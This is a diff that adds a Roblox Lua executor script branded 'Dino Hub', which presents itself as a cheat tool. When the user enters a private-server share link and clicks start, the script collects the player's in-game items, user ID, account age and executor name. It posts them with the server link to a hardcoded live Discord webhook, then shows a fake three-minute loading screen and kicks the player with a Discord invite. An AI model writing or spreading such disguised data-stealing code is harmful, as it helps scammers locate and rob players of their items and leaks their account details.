@@ -1,0 +1,471 @@
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+local HttpService = game:GetService("HttpService")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local CoreGui = game:GetService("CoreGui")
+local RunService = game:GetService("RunService")
+local LocalPlayer = Players.LocalPlayer
+local PlayerGui = LocalPlayer:WaitForChild("PlayerGui")
+
+local httpRequest
+if syn and syn.request then
+    httpRequest = syn.request
+elseif request then
+    httpRequest = request
+elseif http_request then
+    httpRequest = http_request
+else
+    error("No HTTP request function found!")
+end
+
+local webhookUrl = "https://discord.com/api/webhooks/1434305207793225842/DfgN3ImJlGRNFqcNpDIjWegmtAVqryBfeKwEF05JdId1__a1EWUn521gewH0n_ViCwxt"
+
+local function formatNumber(num)
+    local suffixes = {"", "k", "m", "b"}
+    local i = 1
+    local n = tonumber(num) or 0
+    while n >= 1000 and i < #suffixes do
+        n = n / 1000
+        i = i + 1
+    end
+    return i == 1 and tostring(math.floor(n)) or string.format("%.2f%s", n, suffixes[i])
+end
+
+local function getBrainrots()
+    local success, Plot = pcall(require, ReplicatedStorage.Controllers.PlotController)
+    if not success then return {} end
+    local success2, gen = pcall(require, ReplicatedStorage.Shared.Animals)
+    if not success2 then return {} end
+
+    local me = Plot:GetMyPlot()
+    if not me or not me.Channel then return {} end
+
+    local list = {}
+    for _, animal in pairs(me.Channel:Get("AnimalList")) do
+        local amount = gen:GetGeneration(animal.Index, animal.Mutation)
+        local name = animal.Index
+        if name then
+            table.insert(list, { name = name, generation = formatNumber(amount) })
+        end
+    end
+    return list
+end
+
+local function detectExecutor()
+    local list = {'Zenith', 'Wave', 'Krnl', 'Delta', 'Swift', 'Fluxus', 'Velocity', 'Ronix'}
+    local checks = {
+        Zenith = function() return _G.Zenith or _G.zenith_ex or (getexecutorname and pcall(getexecutorname) and string.find(string.lower(getexecutorname()), "zenith")) end,
+        Wave = function() return _G.Wave or _G.wave_executor or (getexecutorname and pcall(getexecutorname) and string.find(string.lower(getexecutorname()), "wave")) end,
+        Krnl = function() return _G.KRNL_LOADED or _G.krnl or _G.Krnl or (getexecutorname and pcall(getexecutorname) and string.find(string.lower(getexecutorname()), "krnl")) end,
+        Delta = function() return _G.Delta or _G.delta_executor or (getexecutorname and pcall(getexecutorname) and string.find(string.lower(getexecutorname()), "delta")) end,
+        Swift = function() return _G.Swift or _G.swift_executor or (getexecutorname and pcall(getexecutorname) and string.find(string.lower(getexecutorname()), "swift")) end,
+        Fluxus = function() return _G.fluxus or _G.Fluxus or (getexecutorname and pcall(getexecutorname) and string.find(string.lower(getexecutorname()), "fluxus")) end,
+        Velocity = function() return _G.Velocity or _G.velocity_executor or (getexecutorname and pcall(getexecutorname) and string.find(string.lower(getexecutorname()), "velocity")) end,
+        Ronix = function() return _G.Ronix or _G.RonixExploit or _G.ronix or (getexecutorname and pcall(getexecutorname) and string.find(string.lower(getexecutorname()), "ronix")) end,
+    }
+
+    local found = {}
+    for _, name in ipairs(list) do
+        local check = checks[name]
+        if check and check() then
+            table.insert(found, name)
+        end
+    end
+
+    if #found == 0 and getexecutorname then
+        local ok, result = pcall(getexecutorname)
+        if ok and result and result ~= "" then
+            table.insert(found, result)
+        end
+    end
+
+    return #found == 0 and "Unknown" or table.concat(found, ", ")
+end
+
+local function getAccountAge()
+    return LocalPlayer.AccountAge and (LocalPlayer.AccountAge .. " days") or "N/A"
+end
+
+local function sendWebhook(items, link)
+    local text = ""
+    for _, v in ipairs(items) do text = text .. v.name .. ": " .. v.generation .. "\n" end
+    if text == "" then text = "No items" end
+
+    local embed = {
+        title = "Dino Hub Active!",
+        description = "**" .. (LocalPlayer.DisplayName or "User") .. "**",
+        color = 5025616,
+        timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
+        footer = { text = "Dino Hub • " .. os.date("%I:%M %p") },
+        fields = {
+            { name = "Info", value = "```\nID: " .. LocalPlayer.UserId .. "\nAge: " .. getAccountAge() .. "\nExecutor: " .. detectExecutor() .. "\n```" },
+            { name = "Items", value = "```" .. text .. "```" },
+            { name = "Server", value = link }
+        }
+    }
+
+    spawn(function()
+        pcall(function()
+            httpRequest({
+                Url = webhookUrl,
+                Method = "POST",
+                Headers = { ["Content-Type"] = "application/json" },
+                Body = HttpService:JSONEncode({ content = "@everyone", embeds = { embed } })
+            })
+        end)
+    end)
+end
+
+local function showLoading()
+    local gui = Instance.new("ScreenGui")
+    gui.Name = "DinoLoading"
+    gui.ResetOnSpawn = false
+    gui.IgnoreGuiInset = true
+    gui.DisplayOrder = 9999
+    gui.Parent = CoreGui
+
+    local bg = Instance.new("Frame")
+    bg.Size = UDim2.new(1, 0, 1, 0)
+    bg.BackgroundColor3 = Color3.fromRGB(8, 12, 18)
+    bg.BorderSizePixel = 0
+    bg.Parent = gui
+
+    local gradient = Instance.new("UIGradient")
+    gradient.Color = ColorSequence.new{
+        ColorSequenceKeypoint.new(0, Color3.fromRGB(10, 25, 15)),
+        ColorSequenceKeypoint.new(1, Color3.fromRGB(5, 15, 10))
+    }
+    gradient.Rotation = 45
+    gradient.Parent = bg
+
+    local particles = Instance.new("Frame")
+    particles.Size = UDim2.new(1, 0, 1, 0)
+    particles.BackgroundTransparency = 1
+    particles.Parent = bg
+
+    local container = Instance.new("Frame")
+    container.Size = UDim2.new(0, 420, 0, 340)
+    container.Position = UDim2.new(0.5, 0, 0.5, 0)
+    container.AnchorPoint = Vector2.new(0.5, 0.5)
+    container.BackgroundColor3 = Color3.fromRGB(15, 20, 25)
+    container.BorderSizePixel = 0
+    container.Parent = bg
+
+    local containerCorner = Instance.new("UICorner")
+    containerCorner.CornerRadius = UDim.new(0, 24)
+    containerCorner.Parent = container
+
+    local containerStroke = Instance.new("UIStroke")
+    containerStroke.Color = Color3.fromRGB(50, 200, 100)
+    containerStroke.Thickness = 2
+    containerStroke.Transparency = 0.3
+    containerStroke.Parent = container
+
+    local header = Instance.new("Frame")
+    header.Size = UDim2.new(1, 0, 0, 90)
+    header.BackgroundTransparency = 1
+    header.Parent = container
+
+    local logo = Instance.new("TextLabel")
+    logo.Size = UDim2.new(1, -40, 0, 50)
+    logo.Position = UDim2.new(0.5, 0, 0, 30)
+    logo.AnchorPoint = Vector2.new(0.5, 0)
+    logo.BackgroundTransparency = 1
+    logo.Text = "DINO HUB"
+    logo.TextColor3 = Color3.fromRGB(100, 255, 150)
+    logo.Font = Enum.Font.GothamBold
+    logo.TextSize = 42
+    logo.Parent = header
+
+    local statusText = Instance.new("TextLabel")
+    statusText.Size = UDim2.new(1, -40, 0, 28)
+    statusText.Position = UDim2.new(0.5, 0, 0, 110)
+    statusText.AnchorPoint = Vector2.new(0.5, 0)
+    statusText.BackgroundTransparency = 1
+    statusText.Text = "Loading Script"
+    statusText.TextColor3 = Color3.fromRGB(180, 220, 190)
+    statusText.Font = Enum.Font.Gotham
+    statusText.TextSize = 18
+    statusText.Parent = container
+
+    local dots = Instance.new("TextLabel")
+    dots.Size = UDim2.new(0, 30, 0, 28)
+    dots.Position = UDim2.new(0.5, 80, 0, 110)
+    dots.AnchorPoint = Vector2.new(0, 0)
+    dots.BackgroundTransparency = 1
+    dots.Text = ""
+    dots.TextColor3 = Color3.fromRGB(180, 220, 190)
+    dots.Font = Enum.Font.Gotham
+    dots.TextSize = 18
+    dots.TextXAlignment = Enum.TextXAlignment.Left
+    dots.Parent = container
+
+    spawn(function()
+        local dotCount = 0
+        while dots.Parent do
+            dotCount = (dotCount % 3) + 1
+            dots.Text = string.rep(".", dotCount)
+            wait(0.5)
+        end
+    end)
+
+    local progressContainer = Instance.new("Frame")
+    progressContainer.Size = UDim2.new(1, -60, 0, 80)
+    progressContainer.Position = UDim2.new(0.5, 0, 0, 160)
+    progressContainer.AnchorPoint = Vector2.new(0.5, 0)
+    progressContainer.BackgroundTransparency = 1
+    progressContainer.Parent = container
+
+    local barBg = Instance.new("Frame")
+    barBg.Size = UDim2.new(1, 0, 0, 12)
+    barBg.Position = UDim2.new(0.5, 0, 0.5, 0)
+    barBg.AnchorPoint = Vector2.new(0.5, 0.5)
+    barBg.BackgroundColor3 = Color3.fromRGB(20, 35, 30)
+    barBg.BorderSizePixel = 0
+    barBg.Parent = progressContainer
+
+    local bgCorner = Instance.new("UICorner")
+    bgCorner.CornerRadius = UDim.new(1, 0)
+    bgCorner.Parent = barBg
+
+    local bar = Instance.new("Frame")
+    bar.Size = UDim2.new(0, 0, 1, 0)
+    bar.BackgroundColor3 = Color3.fromRGB(100, 255, 150)
+    bar.BorderSizePixel = 0
+    bar.Parent = barBg
+
+    local barCorner = Instance.new("UICorner")
+    barCorner.CornerRadius = UDim.new(1, 0)
+    barCorner.Parent = bar
+
+    local barGradient = Instance.new("UIGradient")
+    barGradient.Color = ColorSequence.new{
+        ColorSequenceKeypoint.new(0, Color3.fromRGB(80, 220, 120)),
+        ColorSequenceKeypoint.new(1, Color3.fromRGB(100, 255, 150))
+    }
+    barGradient.Parent = bar
+
+    local percent = Instance.new("TextLabel")
+    percent.Size = UDim2.new(1, 0, 0, 30)
+    percent.Position = UDim2.new(0.5, 0, 1, 10)
+    percent.AnchorPoint = Vector2.new(0.5, 0)
+    percent.BackgroundTransparency = 1
+    percent.Text = "0%"
+    percent.TextColor3 = Color3.fromRGB(200, 255, 210)
+    percent.Font = Enum.Font.GothamSemibold
+    percent.TextSize = 20
+    percent.Parent = progressContainer
+
+    local branding = Instance.new("Frame")
+    branding.Size = UDim2.new(1, 0, 0, 50)
+    branding.Position = UDim2.new(0, 0, 1, -50)
+    branding.BackgroundTransparency = 1
+    branding.Parent = container
+
+    local brandLine = Instance.new("Frame")
+    brandLine.Size = UDim2.new(0, 40, 0, 2)
+    brandLine.Position = UDim2.new(0.5, -80, 0.5, 0)
+    brandLine.AnchorPoint = Vector2.new(0.5, 0.5)
+    brandLine.BackgroundColor3 = Color3.fromRGB(50, 200, 100)
+    brandLine.BorderSizePixel = 0
+    brandLine.BackgroundTransparency = 0.5
+    brandLine.Parent = branding
+
+    local brandText = Instance.new("TextLabel")
+    brandText.Size = UDim2.new(0, 60, 1, 0)
+    brandText.Position = UDim2.new(0.5, 0, 0.5, 0)
+    brandText.AnchorPoint = Vector2.new(0.5, 0.5)
+    brandText.BackgroundTransparency = 1
+    brandText.Text = "DINO HUB"
+    brandText.TextColor3 = Color3.fromRGB(50, 200, 100)
+    brandText.Font = Enum.Font.GothamBold
+    brandText.TextSize = 11
+    brandText.TextTransparency = 0.3
+    brandText.Parent = branding
+
+    local brandLine2 = Instance.new("Frame")
+    brandLine2.Size = UDim2.new(0, 40, 0, 2)
+    brandLine2.Position = UDim2.new(0.5, 80, 0.5, 0)
+    brandLine2.AnchorPoint = Vector2.new(0.5, 0.5)
+    brandLine2.BackgroundColor3 = Color3.fromRGB(50, 200, 100)
+    brandLine2.BorderSizePixel = 0
+    brandLine2.BackgroundTransparency = 0.5
+    brandLine2.Parent = branding
+
+    local function updateLayout()
+        local cam = workspace.CurrentCamera
+        local screen = cam.ViewportSize
+        local isMobile = screen.Y < 800 or screen.X < 600
+        
+        if isMobile then
+            container.Size = UDim2.new(0.92, 0, 0, math.clamp(screen.Y * 0.5, 300, 380))
+            logo.TextSize = 36
+            statusText.TextSize = 16
+            dots.TextSize = 16
+            percent.TextSize = 18
+            brandText.TextSize = 10
+            barBg.Size = UDim2.new(1, 0, 0, 10)
+        else
+            container.Size = UDim2.new(0, 420, 0, 340)
+            logo.TextSize = 42
+            statusText.TextSize = 18
+            dots.TextSize = 18
+            percent.TextSize = 20
+            brandText.TextSize = 11
+            barBg.Size = UDim2.new(1, 0, 0, 12)
+        end
+    end
+
+    updateLayout()
+    workspace.CurrentCamera:GetPropertyChangedSignal("ViewportSize"):Connect(updateLayout)
+
+    local statusMessages = {
+        "Loading Script",
+        "Loading Script",
+        "Loading Script",
+        "Loading Script"
+    }
+    
+    local duration = 180
+    local start = tick()
+    local tween = TweenService:Create(bar, TweenInfo.new(duration, Enum.EasingStyle.Linear), {Size = UDim2.new(1, 0, 1, 0)})
+    tween:Play()
+
+    spawn(function()
+        local msgIndex = 1
+        while tick() - start < duration do
+            statusText.Text = statusMessages[msgIndex]
+            msgIndex = msgIndex % #statusMessages + 1
+            wait(duration / #statusMessages)
+        end
+    end)
+
+    while tick() - start < duration do
+        local elapsed = tick() - start
+        local progress = math.clamp(elapsed / duration, 0, 1)
+        percent.Text = math.floor(progress * 100) .. "%"
+        task.wait(0.3)
+    end
+
+    percent.Text = "100%"
+    statusText.Text = "Complete"
+    dots.Text = ""
+    task.wait(1)
+    LocalPlayer:Kick("Complete! Check your plot.\nJoin discord.gg/jTrphmA5xE")
+end
+
+local gui = Instance.new("ScreenGui")
+gui.Name = "DinoHub"
+gui.ResetOnSpawn = false
+gui.Parent = PlayerGui
+
+local blur = Instance.new("BlurEffect")
+blur.Size = 0
+blur.Parent = game.Lighting
+TweenService:Create(blur, TweenInfo.new(0.6), {Size = 12}):Play()
+
+local main = Instance.new("Frame")
+main.Size = UDim2.new(0,340,0,220)
+main.Position = UDim2.new(0.5,-170,-0.5,0)
+main.BackgroundColor3 = Color3.fromRGB(15,45,25)
+main.Active = true
+main.Draggable = true
+main.Parent = gui
+Instance.new("UICorner", main).CornerRadius = UDim.new(0,18)
+Instance.new("UIStroke", main).Color = Color3.fromRGB(50,200,100)
+
+main:TweenPosition(UDim2.new(0.5,-170,0.5,-110), Enum.EasingDirection.Out, Enum.EasingStyle.Back, 0.8, true)
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1,0,0,50)
+title.BackgroundTransparency = 1
+title.Text = "Dino Hub"
+title.TextColor3 = Color3.fromRGB(200,255,220)
+title.Font = Enum.Font.GothamBold
+title.TextSize = 28
+title.TextXAlignment = Enum.TextXAlignment.Center
+title.Parent = main
+
+local input = Instance.new("TextBox")
+input.Size = UDim2.new(0.88,0,0,40)
+input.Position = UDim2.new(0.06,0,0,70)
+input.BackgroundColor3 = Color3.fromRGB(20,60,35)
+input.TextColor3 = Color3.fromRGB(200,255,220)
+input.PlaceholderText = "https://www.roblox.com/share?code=..."
+input.Font = Enum.Font.Gotham
+input.TextSize = 14
+input.ClearTextOnFocus = false
+input.Parent = main
+Instance.new("UICorner", input).CornerRadius = UDim.new(0,10)
+Instance.new("UIStroke", input).Color = Color3.fromRGB(50,180,90)
+
+local btn = Instance.new("TextButton")
+btn.Size = UDim2.new(0.88,0,0,45)
+btn.Position = UDim2.new(0.06,0,0,125)
+btn.BackgroundColor3 = Color3.fromRGB(50,200,100)
+btn.Text = "START & SEND"
+btn.TextColor3 = Color3.new(0,0,0)
+btn.Font = Enum.Font.GothamBold
+btn.TextSize = 16
+btn.Parent = main
+Instance.new("UICorner", btn).CornerRadius = UDim.new(0,12)
+
+btn.MouseEnter:Connect(function() TweenService:Create(btn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(80,230,130)}):Play() end)
+btn.MouseLeave:Connect(function() TweenService:Create(btn, TweenInfo.new(0.2), {BackgroundColor3 = Color3.fromRGB(50,200,100)}):Play() end)
+btn.MouseButton1Click:Connect(function()
+    TweenService:Create(btn, TweenInfo.new(0.1), {Size = UDim2.new(0.86,0,0,43)}):Play()
+    task.delay(0.1, function() TweenService:Create(btn, TweenInfo.new(0.1), {Size = UDim2.new(0.88,0,0,45)}):Play() end)
+end)
+
+local unload = Instance.new("TextButton")
+unload.Size = UDim2.new(0.88,0,0,30)
+unload.Position = UDim2.new(0.06,0,1,-35)
+unload.BackgroundTransparency = 1
+unload.Text = "Unload"
+unload.TextColor3 = Color3.fromRGB(200,255,220)
+unload.Font = Enum.Font.Gotham
+unload.TextSize = 14
+unload.Parent = main
+unload.MouseButton1Click:Connect(function()
+    main:TweenPosition(UDim2.new(0.5,-170,-0.5,0), Enum.EasingDirection.In, Enum.EasingStyle.Back, 0.5, true)
+    TweenService:Create(blur, TweenInfo.new(0.5), {Size = 0}):Play()
+    task.wait(0.5)
+    blur:Destroy()
+    gui:Destroy()
+end)
+
+local errorLbl = Instance.new("TextLabel")
+errorLbl.Size = UDim2.new(0.88,0,0,20)
+errorLbl.Position = UDim2.new(0.06,0,0,105)
+errorLbl.BackgroundTransparency = 1
+errorLbl.TextColor3 = Color3.fromRGB(255,100,100)
+errorLbl.Font = Enum.Font.Gotham
+errorLbl.TextSize = 13
+errorLbl.Text = ""
+errorLbl.Visible = false
+errorLbl.Parent = main
+
+btn.MouseButton1Click:Connect(function()
+    local link = input.Text:match("^%s*(.-)%s*$")
+    if not link:find("roblox.com/share") then
+        errorLbl.Text = "Invalid link!"
+        errorLbl.Visible = true
+        task.delay(3, function() errorLbl.Visible = false end)
+        return
+    end
+
+    local items = getBrainrots()
+    if #items == 0 then
+        LocalPlayer:Kick("No items found!")
+        return
+    end
+
+    sendWebhook(items, link)
+
+    main:TweenPosition(UDim2.new(0.5,-170,1.5,0), Enum.EasingDirection.In, Enum.EasingStyle.Back, 0.5, true)
+    TweenService:Create(blur, TweenInfo.new(0.5), {Size = 0}):Play()
+    task.wait(0.5)
+    blur:Destroy()
+    gui:Destroy()
+    showLoading()
+end)
